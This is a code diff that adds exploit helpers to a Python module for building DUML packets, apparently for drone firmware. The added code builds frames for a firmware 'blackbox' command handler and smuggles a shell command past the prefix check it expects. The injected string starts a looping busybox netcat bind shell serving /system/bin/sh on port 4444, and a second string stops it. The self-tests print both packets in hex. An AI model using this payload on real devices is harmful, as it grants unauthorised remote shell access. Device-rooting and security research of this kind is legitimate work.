@@ -142,6 +142,45 @@ def enable_plan():
     )
 
 
+# --- N3 (zv300) blackbox command channel --------------------------------------
+# Readable reference only (e420z-app/exploit/spawn_shell.py, n3_file.py): N3 firmware
+# answers cmd_set 0x19 / cmd_id 0x31 on the same bulk endpoints with a handler that
+# takes a shell string out of the payload. The handler strncmp()s a prefix it expects,
+# so every command starts with that prefix and closes the quote before the real work
+# runs. Replies carry the same cmd_set / cmd_id. Command length travels in one byte.
+N3_DST = 0x5D
+N3_CMD_SET = 0x19
+N3_CMD_ID = 0x31
+N3_ACK = 0x40
+N3_SEQ = 0x9000
+N3_PREFIX = 'foo'
+N3_SHELL_HOST = '192.168.60.2'
+N3_SHELL_PORT = 4444
+
+# The listening shell is re-armed by a loop, so a session survives one dropped client.
+N3_STOP_CMD = "%s;pkill -f 'busybox nc -l -p %d'" % (N3_PREFIX, N3_SHELL_PORT)
+N3_SHELL_CMD = ("%s';(while true; do /system/xbin/busybox nc -l -p %d -e /system/bin/sh; "
+                "done 2>/dev/null &)" % (N3_PREFIX, N3_SHELL_PORT))
+
+
+def n3_cmd_pkt(cmd, seq=N3_SEQ):
+    """Blackbox command frame: 01 02 00 <len> <command bytes> 00 inside a DUML frame."""
+    b = cmd.encode() if isinstance(cmd, str) else bytes(cmd)
+    if not b:
+        raise ValueError('empty command')
+    if len(b) > 0xFF:
+        raise ValueError('command too long for one length byte: %d' % len(b))
+    payload = bytes([1, 2, 0, len(b)]) + b + b'\x00'
+    return make_pkt(N3_DST, N3_CMD_SET, N3_CMD_ID, payload, N3_ACK, seq)
+
+
+def n3_reply_payload(pkt):
+    """Payload of a blackbox answer frame, or None for any other frame."""
+    if pkt_kind(pkt) != (N3_CMD_SET, N3_CMD_ID) or len(pkt) < 13:
+        return None
+    return pkt[11:-2]
+
+
 def reassemble(blob):
     """Concatenate DUML frame payloads, dropping 0x55 header + crc16."""
     out = bytearray()
@@ -205,4 +244,16 @@ if __name__ == '__main__':
     assert {pkt_kind(x) for x in p['handshake']} == HANDSHAKE_KINDS
     assert pkt_kind(identity_pkt()) == IDENTITY_KIND and identity_pkt()[5] == 0x3C
     assert len(dev_scan_candidates()) == 15 and all(pkt_kind(x)[0] == CMDSET_WMS for x in dev_scan_candidates())
+    shell = n3_cmd_pkt(N3_SHELL_CMD)
+    stop = n3_cmd_pkt(N3_STOP_CMD, N3_SEQ + 1)
+    assert len(N3_SHELL_CMD.encode()) <= 0xFF and len(N3_STOP_CMD.encode()) <= 0xFF
+    for pkt in (shell, stop):
+        assert pkt[0] == 0x55 and pkt[5] == N3_DST and pkt[8] == N3_ACK
+        assert pkt_kind(pkt) == (N3_CMD_SET, N3_CMD_ID)
+        assert n3_reply_payload(pkt) == pkt[11:-2] == reassemble(pkt)[7:]
+    assert shell[11:14] == bytes([1, 2, 0]) and shell[14] == len(N3_SHELL_CMD.encode())
+    assert shell[15:18] == b'foo' and shell[-3] == 0
+    assert n3_reply_payload(adb_enable_pkt()) is None
     print('duml self-check OK; enable packet', ref)
+    print('n3 blackbox shell packet', shell.hex())
+    print('n3 blackbox stop packet ', stop.hex())
